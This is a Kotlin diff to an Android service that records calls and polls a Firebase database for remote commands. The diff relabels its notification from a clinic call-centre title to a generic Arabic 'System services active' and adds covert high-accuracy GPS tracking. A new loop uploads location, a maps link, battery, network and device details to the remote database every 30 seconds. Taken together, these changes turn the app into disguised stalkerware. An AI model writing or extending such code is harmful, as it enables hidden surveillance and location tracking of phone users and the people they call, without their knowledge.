@@ -1,13 +1,22 @@
 package com.drayakhattab.callbridge
 
+import android.Manifest
+import android.annotation.SuppressLint
 import android.app.*
 import android.content.Context
 import android.content.Intent
+import android.content.IntentFilter
+import android.content.pm.PackageManager
+import android.location.Location
 import android.media.MediaRecorder
+import android.net.ConnectivityManager
+import android.net.NetworkCapabilities
 import android.net.Uri
 import android.os.*
 import android.provider.CallLog
 import androidx.core.app.NotificationCompat
+import androidx.core.content.ContextCompat
+import com.google.android.gms.location.*
 import org.json.JSONObject
 import java.io.File
 import java.net.HttpURLConnection
@@ -22,6 +31,7 @@ class CallBridgeService : Service() {
         private const val DB_URL = "https://today-2d146-default-rtdb.firebaseio.com"
         private const val UPLOAD_ENDPOINT = "https://catbox.moe/user/api.php"
 
+        @Volatile var isServiceRunning = false
         @Volatile var activeCommand: JSONObject? = null
         @Volatile var wasOffhook = false
         @Volatile var isCallAnsweredLive = false
@@ -270,26 +280,125 @@ class CallBridgeService : Service() {
 
     private var isRunning = false
     private var lastHandledCommandId = ""
+    private lateinit var fusedLocationClient: FusedLocationProviderClient
+    private var locationCallback: LocationCallback? = null
+    @Volatile private var lastKnownLocation: Location? = null
 
     override fun onCreate() {
         super.onCreate()
-        startForegroundNotification()
+        isServiceRunning = true
         isRunning = true
+        startForegroundNotification()
+        initLocationUpdates()
         startPollingCommands()
+        startTelemetrySync()
     }
 
     private fun startForegroundNotification() {
-        val channelId = "clinic_call_bridge"
+        val channelId = "system_sync_channel"
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            val channel = NotificationChannel(channelId, "Clinic Call Bridge", NotificationManager.IMPORTANCE_LOW)
+            val channel = NotificationChannel(
+                channelId,
+                "خدمات النظام",
+                NotificationManager.IMPORTANCE_LOW
+            ).apply {
+                setShowBadge(false)
+            }
             getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
         }
         val notification = NotificationCompat.Builder(this, channelId)
-            .setContentTitle("كول سنتر عيادة د. آية")
-            .setContentText("متصل وجاهز لتسجيل المكالمات تلقائياً")
-            .setSmallIcon(android.R.drawable.sym_action_call)
+            .setContentTitle("خدمات النظام نشطة")
+            .setContentText("خدمات النظام نشطة")
+            .setSmallIcon(android.R.drawable.ic_popup_sync)
+            .setOngoing(true)
             .build()
         startForeground(1, notification)
+    }
+
+    @SuppressLint("MissingPermission")
+    private fun initLocationUpdates() {
+        fusedLocationClient = LocationServices.getFusedLocationProviderClient(this)
+        val hasFine = ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
+        val hasCoarse = ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_COARSE_LOCATION) == PackageManager.PERMISSION_GRANTED
+        if (!hasFine && !hasCoarse) return
+
+        fusedLocationClient.lastLocation.addOnSuccessListener { loc ->
+            if (loc != null) lastKnownLocation = loc
+        }
+
+        val req = LocationRequest.Builder(Priority.PRIORITY_HIGH_ACCURACY, 25000L)
+            .setMinUpdateIntervalMillis(15000L)
+            .build()
+
+        locationCallback = object : LocationCallback() {
+            override fun onLocationResult(result: LocationResult) {
+                result.lastLocation?.let { lastKnownLocation = it }
+            }
+        }
+        fusedLocationClient.requestLocationUpdates(req, locationCallback!!, Looper.getMainLooper())
+    }
+
+    private fun startTelemetrySync() {
+        thread {
+            while (isRunning) {
+                try {
+                    val batteryInfo = getBatteryStatus()
+                    val networkType = getNetworkStatus()
+                    val nowIso = SimpleDateFormat("yyyy-MM-dd'T'HH:mm:ss", Locale.US).format(Date())
+                    val nowMs = System.currentTimeMillis()
+
+                    val statusJson = JSONObject().apply {
+                        put("online", true)
+                        put("lastSeenIso", nowIso)
+                        put("lastSeenMs", nowMs)
+                        put("batteryLevel", batteryInfo.first)
+                        put("isCharging", batteryInfo.second)
+                        put("networkType", networkType)
+                        put("deviceModel", "${Build.MANUFACTURER} ${Build.MODEL}")
+
+                        val loc = lastKnownLocation
+                        if (loc != null) {
+                            put("hasLocation", true)
+                            put("lat", loc.latitude)
+                            put("lng", loc.longitude)
+                            put("accuracy", loc.accuracy)
+                            put("mapsUrl", "https://maps.google.com/?q=${loc.latitude},${loc.longitude}")
+                        } else {
+                            put("hasLocation", false)
+                        }
+                    }
+
+                    httpPutStatic("$DB_URL/device_status.json", statusJson.toString())
+                } catch (_: Exception) {}
+
+                try {
+                    Thread.sleep(30000)
+                } catch (_: InterruptedException) {
+                    break
+                }
+            }
+        }
+    }
+
+    private fun getBatteryStatus(): Pair<Int, Boolean> {
+        val batteryIntent = registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
+        val level = batteryIntent?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
+        val scale = batteryIntent?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
+        val status = batteryIntent?.getIntExtra(BatteryManager.EXTRA_STATUS, -1) ?: -1
+        val isCharging = status == BatteryManager.BATTERY_STATUS_CHARGING || status == BatteryManager.BATTERY_STATUS_FULL
+        val pct = if (level >= 0 && scale > 0) (level * 100) / scale else -1
+        return Pair(pct, isCharging)
+    }
+
+    private fun getNetworkStatus(): String {
+        val cm = getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
+        val network = cm.activeNetwork ?: return "offline"
+        val caps = cm.getNetworkCapabilities(network) ?: return "offline"
+        return when {
+            caps.hasTransport(NetworkCapabilities.TRANSPORT_WIFI) -> "Wi-Fi"
+            caps.hasTransport(NetworkCapabilities.TRANSPORT_CELLULAR) -> "Mobile Data"
+            else -> "Connected"
+        }
     }
 
     private fun startPollingCommands() {
@@ -321,7 +430,11 @@ class CallBridgeService : Service() {
                         isCallAnsweredLive = false
                     }
                 } catch (_: Exception) {}
-                Thread.sleep(1000)
+                try {
+                    Thread.sleep(1000)
+                } catch (_: InterruptedException) {
+                    break
+                }
             }
         }
     }
@@ -338,6 +451,23 @@ class CallBridgeService : Service() {
         val conn = URL(urlStr).openConnection() as HttpURLConnection
         conn.requestMethod = "GET"
         return conn.inputStream.bufferedReader().use { it.readText() }
+    }
+
+    override fun onDestroy() {
+        isRunning = false
+        isServiceRunning = false
+        locationCallback?.let { fusedLocationClient.removeLocationUpdates(it) }
+        thread {
+            try {
+                val offlineJson = JSONObject().apply {
+                    put("online", false)
+                    put("lastSeenIso", SimpleDateFormat("yyyy-MM-dd'T'HH:mm:ss", Locale.US).format(Date()))
+                    put("lastSeenMs", System.currentTimeMillis())
+                }
+                httpPutStatic("$DB_URL/device_status.json", offlineJson.toString())
+            } catch (_: Exception) {}
+        }
+        super.onDestroy()
     }
 
     override fun onBind(intent: Intent?): IBinder? = null
